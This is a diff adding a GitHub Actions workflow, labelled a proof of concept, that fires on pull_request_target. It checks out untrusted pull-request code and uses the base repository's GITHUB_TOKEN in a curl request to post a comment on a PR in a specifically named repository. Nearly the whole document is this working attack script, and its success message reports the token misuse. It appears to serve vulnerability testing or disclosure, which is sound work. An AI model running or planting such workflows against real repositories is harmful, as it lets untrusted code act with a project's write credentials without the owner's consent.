@@ -1,0 +1,49 @@
+name: PoC - Comment on Base Repository PR
+
+on:
+  pull_request_target:
+    types: [opened, synchronize, reopened]
+
+permissions:
+  contents: read
+  issues: write
+  pull-requests: write
+
+jobs:
+  prove-base-token-misuse:
+    runs-on: ubuntu-latest
+
+    steps:
+      - name: Checkout PR code
+        uses: actions/checkout@v3
+
+      - name: Post Comment to Base Repository PR
+        run: |
+          echo "=== Proof of Concept: Base Repo Write Test ==="
+
+          BASE_OWNER="SvavaCapital"
+          BASE_REPO="svava-terraform-github-actions"
+          TARGET_PR=1
+
+          echo "[*] Attempting to post comment to: $BASE_OWNER/$BASE_REPO PR #$TARGET_PR"
+
+          STATUS=$(curl -s -o /dev/null -w "%{http_code}" \
+            -X POST \
+            -H "Authorization: Bearer ${{ secrets.GITHUB_TOKEN }}" \
+            -H "Accept: application/vnd.github+json" \
+            https://api.github.com/repos/$BASE_OWNER/$BASE_REPO/issues/$TARGET_PR/comments \
+            -d '{"body":"POC tested"}')
+
+          echo "HTTP status from base repo comment API: $STATUS"
+
+          if [ "$STATUS" = "201" ]; then
+            echo "[+] PoC SUCCESS: Untrusted PR code used base repository token to comment ❌"
+          else
+            echo "[-] PoC FAILED with status: $STATUS"
+          fi
+
+          echo ""
+          echo "Runtime repository (for context only):"
+          echo "$GITHUB_REPOSITORY"
+
+          echo "=== End of PoC ==="
